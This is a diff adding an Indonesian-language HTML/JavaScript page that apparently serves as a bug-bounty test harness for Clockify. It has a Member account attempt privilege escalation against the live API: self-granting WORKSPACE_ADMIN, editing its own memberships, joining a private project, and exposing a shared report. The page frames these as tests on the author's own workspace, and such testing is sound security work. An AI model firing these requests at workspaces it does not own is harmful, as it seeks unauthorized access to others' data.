@@ -1,0 +1,164 @@
+<!doctype html>
+<html lang="id">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta http-equiv="Content-Security-Policy" content="default-src 'none'; style-src 'unsafe-inline'; script-src 'unsafe-inline'; connect-src https://api.clockify.me https://reports.api.clockify.me">
+<title>yanlabs clockify check</title>
+<style>
+body{font-family:ui-monospace,Menlo,Consolas,monospace;background:#0a0e12;color:#e6edf3;margin:2rem auto;max-width:56rem;padding:0 1rem}
+label{display:block;margin:.8rem 0 .3rem;color:#9fb0c0}
+input{width:100%;box-sizing:border-box;padding:.6rem;background:#111820;color:#e6edf3;border:1px solid #233140;border-radius:.4rem}
+button{margin:.6rem .4rem .6rem 0;padding:.6rem 1rem;background:#12351f;color:#e6edf3;border:1px solid #3fb950;border-radius:.4rem;cursor:pointer}
+button.write{background:#3a2410;border-color:#d29922}
+button:disabled{opacity:.45;cursor:wait}
+pre{background:#111820;border:1px solid #233140;border-radius:.4rem;padding:1rem;white-space:pre-wrap;word-break:break-word;min-height:12rem}
+.note{color:#9fb0c0;line-height:1.6}
+</style>
+</head>
+<body>
+<h1>yanlabs clockify check</h1>
+<p class="note">Uji manual privilege escalation sentinel1 (Member) di workspace sentinel sendiri. API key hanya dipakai sebagai header <b>X-Api-Key</b> ke api.clockify.me / reports.api.clockify.me, tidak disimpan (tanpa localStorage/sessionStorage), tidak dikirim ke tempat lain, dan teredaksi dari output. Jalankan berurutan, satu variabel per request, <b>stop di bukti lolos pertama</b> lalu verifikasi dampak dari owner.</p>
+
+<label for="apiKey">API key sentinel1 (X-Api-Key)</label>
+<input id="apiKey" type="password" autocomplete="off" spellcheck="false">
+<label for="workspaceId">Workspace ID (external)</label>
+<input id="workspaceId" type="text" autocomplete="off" spellcheck="false" value="6b2541fb067e1beec0ec9ca1">
+<label for="userId">Clockify userId sentinel1 (terisi otomatis dari langkah 1a bila kosong)</label>
+<input id="userId" type="text" autocomplete="off" spellcheck="false" placeholder="jangan pakai workspaceUserId akun CAKE">
+<label for="projectId">Private project ID</label>
+<input id="projectId" type="text" autocomplete="off" spellcheck="false" value="6b2542ae77b92eb6077c1798">
+<label for="reportId">Shared report ID (non-publik, visibleToUsers hanya owner)</label>
+<input id="reportId" type="text" autocomplete="off" spellcheck="false" value="6b25714c3c4ee95d2ce12c36">
+<label for="reportName">Nama shared report persis (wajib di body PUT; isi dari owner sebelum langkah 5)</label>
+<input id="reportName" type="text" autocomplete="off" spellcheck="false" placeholder="nama report sentinel">
+
+<div>
+<button id="btnUser">1a. GET /v1/user (baseline identitas)</button>
+<button id="btnRoles">1b. GET users?include-roles + roles/granted-permissions diri</button>
+<button id="btnGrant" class="write">2. POST manager self-grant WORKSPACE_ADMIN</button>
+<button id="btnBulk" class="write">3. PUT bulk membership no-op diri</button>
+<button id="btnProject" class="write">4. POST private project membership diri</button>
+<button id="btnReportPublic" class="write">5a. PUT shared report isPublic=true</button>
+<button id="btnReportVisible" class="write">5b. PUT shared report visibleToUsers=[diri]</button>
+<button id="btnClear">Bersihkan output</button>
+</div>
+
+<pre id="out">Siap. Isi API key sentinel1, jalankan 1a lalu 1b sebagai baseline. Aman: write ditolak 401/403 dan state tidak berubah. Lolos 2xx = stop, verifikasi dari owner, jangan lanjut varian lain.</pre>
+
+<script>
+const API = "https://api.clockify.me/api";
+const REPORTS = "https://reports.api.clockify.me";
+const out = document.getElementById("out");
+const buttons = [...document.querySelectorAll("button")];
+
+function val(id){ return document.getElementById(id).value.trim(); }
+function redact(text){
+  let s = String(text);
+  const secret = val("apiKey");
+  if (secret) s = s.split(secret).join("[REDACTED]");
+  return s;
+}
+function log(line){ out.textContent += "\n" + redact(line); }
+function setBusy(b){ buttons.forEach(x => x.disabled = b); }
+function needUser(label){
+  if (!val("userId")) { log(label + " -> userId kosong, jalankan 1a dulu atau isi manual."); return false; }
+  return true;
+}
+
+async function call(label, base, method, path, body){
+  const key = val("apiKey");
+  if (!key) { log(label + " -> API key belum diisi."); return null; }
+  setBusy(true);
+  log("\n" + label + " " + method + " " + base + path + (body ? " body=" + JSON.stringify(body) : ""));
+  try {
+    const res = await fetch(base + path, {
+      method,
+      headers: {
+        "X-Api-Key": key,
+        ...(body ? {"Content-Type": "application/json"} : {})
+      },
+      ...(body ? {body: JSON.stringify(body)} : {})
+    });
+    const text = await res.text();
+    log("HTTP " + res.status);
+    log(text.slice(0, 4000) || "(body kosong)");
+    if (method !== "GET" && res.status >= 200 && res.status < 300) {
+      log(">>> WRITE LOLOS " + res.status + " — STOP. Verifikasi state/dampak dari owner, jangan lanjut varian lain.");
+    }
+    return {status: res.status, text};
+  } catch (e) {
+    log("ERROR " + e.message + " (cek CORS/jaringan; request mungkin tidak sampai — bukan negatif keamanan)");
+    return null;
+  } finally { setBusy(false); }
+}
+
+function ws(){ return encodeURIComponent(val("workspaceId")); }
+function self(){ return encodeURIComponent(val("userId")); }
+
+document.getElementById("btnUser").onclick = async () => {
+  const r = await call("1a user", API, "GET", "/v1/user");
+  if (r && !val("userId")) {
+    try {
+      const j = JSON.parse(r.text);
+      if (j.id) {
+        document.getElementById("userId").value = j.id;
+        log("userId terisi dari GET /v1/user.");
+      }
+    } catch (_) {}
+  }
+};
+
+document.getElementById("btnRoles").onclick = async () => {
+  await call("1b users-include-roles", API, "GET",
+    "/v1/workspaces/" + ws() + "/users?include-roles=true");
+  if (!needUser("1b roles")) return;
+  await call("1b roles-diri", API, "GET",
+    "/workspaces/" + ws() + "/users/" + self() + "/roles");
+  await call("1b granted-permissions-diri", API, "GET",
+    "/workspaces/" + ws() + "/users/" + self() + "/granted-permissions");
+};
+
+document.getElementById("btnGrant").onclick = () => {
+  if (!needUser("2 self-grant")) return;
+  if (!confirm("POST manager self-grant WORKSPACE_ADMIN untuk diri sendiri?")) return;
+  call("2 self-grant", API, "POST",
+    "/v1/workspaces/" + ws() + "/users/" + self() + "/roles",
+    {entityId: val("userId"), role: "WORKSPACE_ADMIN"});
+};
+
+document.getElementById("btnBulk").onclick = () => {
+  if (!needUser("3 bulk")) return;
+  if (!confirm("PUT bulk membership no-op (diri, ACTIVE, isLimited=false)?")) return;
+  call("3 bulk-noop", API, "PUT",
+    "/workspaces/" + ws() + "/users/memberships/bulk",
+    {userFilter: {contains: "CONTAINS_ONLY", ids: [val("userId")], statuses: ["ACTIVE"]},
+     membershipStatus: "ACTIVE", isLimited: false});
+};
+
+document.getElementById("btnProject").onclick = () => {
+  if (!needUser("4 project-membership")) return;
+  if (!confirm("POST tambah diri ke private project sentinel?")) return;
+  call("4 project-membership", API, "POST",
+    "/v1/workspaces/" + ws() + "/projects/" + encodeURIComponent(val("projectId")) + "/memberships",
+    {userIds: [val("userId")]});
+};
+
+function reportPut(label, extra){
+  if (!val("reportName")) { log(label + " -> nama report kosong; PUT wajib name persis, isi dulu dari owner."); return; }
+  if (!confirm(label + " shared report sentinel?")) return;
+  call(label, REPORTS, "PUT",
+    "/v1/workspaces/" + ws() + "/shared-reports/" + encodeURIComponent(val("reportId")),
+    Object.assign({name: val("reportName")}, extra));
+}
+document.getElementById("btnReportPublic").onclick = () =>
+  reportPut("5a report-isPublic", {isPublic: true});
+document.getElementById("btnReportVisible").onclick = () => {
+  if (!needUser("5b report-visible")) return;
+  reportPut("5b report-visibleToUsers", {isPublic: false, visibleToUsers: [val("userId")]});
+};
+
+document.getElementById("btnClear").onclick = () => { out.textContent = "Output dibersihkan."; };
+</script>
+</body>
+</html>
